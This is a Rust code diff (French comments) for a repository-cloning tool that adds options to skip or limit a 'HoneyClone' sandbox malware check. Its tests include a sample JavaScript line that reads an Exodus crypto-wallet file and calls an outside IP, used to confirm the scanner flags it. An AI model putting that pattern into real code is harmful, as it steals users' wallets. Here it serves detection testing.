@@ -17,7 +17,8 @@ type Res<T> = Result<T, String>;
 
 #[derive(Clone, Debug, Serialize, PartialEq)]
 pub struct Verdict {
-    /// « clean », « suspect », « caught », ou « unknown » si rien n'a pu être vérifié.
+    /// « clean », « suspect », « caught », « unknown » si rien n'a pu être vérifié,
+    /// ou « skipped » si l'utilisateur n'a pas voulu de vérification.
     pub level: &'static str,
     pub reasons: Vec<String>,
     pub note: String,
@@ -55,6 +56,17 @@ pub struct Cloner {
     view: Mutex<Option<View>>,
     held: Mutex<Option<Held>>,
     stop: AtomicBool,
+    gentle: AtomicBool,
+}
+
+/// Ce qui est demandé pour ce clonage.
+#[derive(Clone, Copy)]
+pub struct Care {
+    pub check: bool,
+    /// Aussi dans la machine isolée.
+    pub thorough: bool,
+    /// Une seule machine à la fois.
+    pub gentle: bool,
 }
 
 const PREFIX: &str = ".portique-clone-";
@@ -102,7 +114,7 @@ pub fn clone_link(url: &str, dest: &Path) -> Res<Command> {
 
 // ------------------------------------------------------------ HoneyClone
 
-fn home() -> Option<PathBuf> {
+pub fn home() -> Option<PathBuf> {
     let d = std::env::var_os("HC_DIR").map(PathBuf::from).or_else(|| Some(PathBuf::from(std::env::var_os("USERPROFILE")?).join("honeyclone")))?;
     d.join("honeyclone.py").is_file().then_some(d)
 }
@@ -156,11 +168,11 @@ fn wsl() -> Res<Command> {
 }
 
 /// Le code tourne dans la machine isolée de HoneyClone, sans réseau et avec de faux secrets.
-fn deep(dir: &Path, stop: &AtomicBool) -> Verdict {
+fn deep(dir: &Path, stop: &AtomicBool, gentle: bool) -> Verdict {
     let go = || -> Res<Verdict> {
         let hc = home().and_then(|h| inside(&h.join("honeyclone.py"))).ok_or("HoneyClone est introuvable sur cette machine.")?;
         let at = inside(dir).ok_or("Ce dossier n'est pas accessible depuis WSL.")?;
-        let r = exec::run(wsl()?.args(["timeout", "2400", "python3", &hc, "check", &at]), None, Duration::from_secs(2460), Some(stop));
+        let r = exec::run(wsl()?.args(["env", if gentle { "BR_MACHINES=1" } else { "HC=1" }, "timeout", "2400", "python3", &hc, "check", &at]), None, Duration::from_secs(2460), Some(stop));
         if r.is_err() {
             // Arrêter wsl.exe ne suffit pas : `timeout` transmet l'arrêt aux machines qu'il a lancées.
             let mark = dir.file_name().unwrap_or_default().to_string_lossy().trim_start_matches('.').to_string();
@@ -226,7 +238,7 @@ impl Cloner {
             std::thread::spawn(move || wipe(Path::new(&p)));
             let _ = fs::remove_file(&note);
         }
-        Arc::new(Cloner { note, view: Mutex::new(None), held: Mutex::new(None), stop: AtomicBool::new(false) })
+        Arc::new(Cloner { note, view: Mutex::new(None), held: Mutex::new(None), stop: AtomicBool::new(false), gentle: AtomicBool::new(false) })
     }
 
     pub fn view(&self) -> Option<View> {
@@ -239,7 +251,7 @@ impl Cloner {
         }
     }
 
-    pub fn start(self: &Arc<Self>, name: &str, parent: &Path, thorough: bool, make: impl FnOnce(&Path) -> Res<Command> + Send + 'static, add: Add) -> Res<()> {
+    pub fn start(self: &Arc<Self>, name: &str, parent: &Path, care: Care, make: impl FnOnce(&Path) -> Res<Command> + Send + 'static, add: Add) -> Res<()> {
         let dest = parent.join(name);
         if dest.exists() {
             return Err(format!("{} existe déjà.", dest.display()));
@@ -252,6 +264,7 @@ impl Cloner {
             *v = Some(View { name: name.into(), stage: Stage::Working { step: "Téléchargement".into() } });
         }
         self.stop.store(false, Ordering::SeqCst);
+        self.gentle.store(care.gentle, Ordering::SeqCst);
         let at = parent.join(format!("{PREFIX}{:x}", crate::store::now()));
         let _ = fs::write(&self.note, at.display().to_string());
         let me = self.clone();
@@ -267,11 +280,14 @@ impl Cloner {
                 wipe(&at);
                 return me.set(Stage::Failed { message });
             }
+            if !care.check {
+                return me.settle(Held { at, dest, verdict: Verdict { level: "skipped", reasons: vec![], note: String::new(), deep: false } }, add);
+            }
             me.set(Stage::Working { step: "Lecture du code par HoneyClone".into() });
             let mut v = quick(&at, &me.stop);
-            if thorough && v.level != "caught" {
+            if care.thorough && v.level != "caught" {
                 me.set(Stage::Working { step: "Test dans la machine isolée".into() });
-                v = worst(v, deep(&at, &me.stop));
+                v = worst(v, deep(&at, &me.stop, care.gentle));
             }
             me.settle(Held { at, dest, verdict: v }, add);
         });
@@ -285,7 +301,7 @@ impl Cloner {
             return self.set(Stage::Failed { message: "Annulé. Rien n'a été gardé.".into() });
         }
         match h.verdict.level {
-            "clean" => self.keep(h, add),
+            "clean" | "skipped" => self.keep(h, add),
             "caught" => {
                 wipe(&h.at);
                 self.set(Stage::Refused { verdict: h.verdict });
@@ -329,7 +345,7 @@ impl Cloner {
                 self.set(Stage::Working { step: "Test dans la machine isolée".into() });
                 let me = self.clone();
                 std::thread::spawn(move || {
-                    let verdict = worst(h.verdict, deep(&h.at, &me.stop));
+                    let verdict = worst(h.verdict, deep(&h.at, &me.stop, me.gentle.load(Ordering::SeqCst)));
                     me.settle(Held { verdict, ..h }, add);
                 });
             }
@@ -432,25 +448,27 @@ mod tests {
             }
         };
         let home_dir = root.join("chez moi");
-        let go = |from: PathBuf, name: &str| {
-            c.start(name, &home_dir, false, move |to| {
+        let go = |from: PathBuf, name: &str, check: bool| {
+            c.start(name, &home_dir, Care { check, thorough: false, gentle: false }, move |to| {
                 let mut g = Command::new("git");
                 g.args(["clone", "-q", "--"]).arg(from).arg(to);
                 Ok(g)
             }, add.clone()).unwrap();
             end(&c)
         };
-        let s = go(make("propre", "console.log('bonjour')"), "propre");
+        let s = go(make("propre", "console.log('bonjour')"), "propre", true);
         assert!(matches!(&s, Stage::Done { project: Some(p), .. } if p == "propre"), "{}", serde_json::to_string(&s).unwrap());
         assert!(home_dir.join("propre/a.js").is_file());
 
         let bad = make("louche", "require('https').get('http://203.0.113.9/x');const p=process.env.APPDATA+'/Exodus/exodus.wallet'; require('fs').readFileSync(p)");
-        let s = go(bad, "louche");
+        let s = go(bad.clone(), "louche", true);
         assert!(matches!(&s, Stage::Ask { verdict } if verdict.level == "suspect" && !verdict.reasons.is_empty()), "{}", serde_json::to_string(&s).unwrap());
         assert!(!home_dir.join("louche").exists(), "rien n'arrive avant la réponse");
         c.decide("drop", add.clone()).unwrap();
         assert_eq!(fs::read_dir(&home_dir).unwrap().count(), 1, "le dossier d'attente est effacé");
-        assert!(c.view().is_none() && c.decide("keep", add).is_err());
+        assert!(c.view().is_none() && c.decide("keep", add.clone()).is_err());
+        let s = go(bad, "louche", false);
+        assert!(matches!(&s, Stage::Done { verdict, .. } if verdict.level == "skipped"), "désactivé : gardé sans question");
         fs::remove_dir_all(root).unwrap();
     }
 }
